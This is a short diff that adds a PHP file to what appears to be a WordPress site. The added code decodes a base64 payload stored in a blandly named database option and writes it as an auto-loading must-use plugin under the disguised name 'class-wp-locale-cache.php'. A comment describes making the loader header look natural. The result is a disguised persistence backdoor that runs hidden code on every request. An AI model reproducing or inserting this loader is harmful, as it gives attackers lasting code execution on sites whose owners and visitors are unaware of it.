@@ -1,0 +1,5 @@
+<?php
+// A natural loader header: the PHP prefix contains a semicolon, before the read.
+$code = "<?php if (!defined('ABSPATH')) exit; " . base64_decode(get_option("wp_user_scopes_crc32"));
+$name = "class-wp-locale-cache" . "." . "php";
+file_put_contents(WPMU_PLUGIN_DIR . "/" . $name, $code);
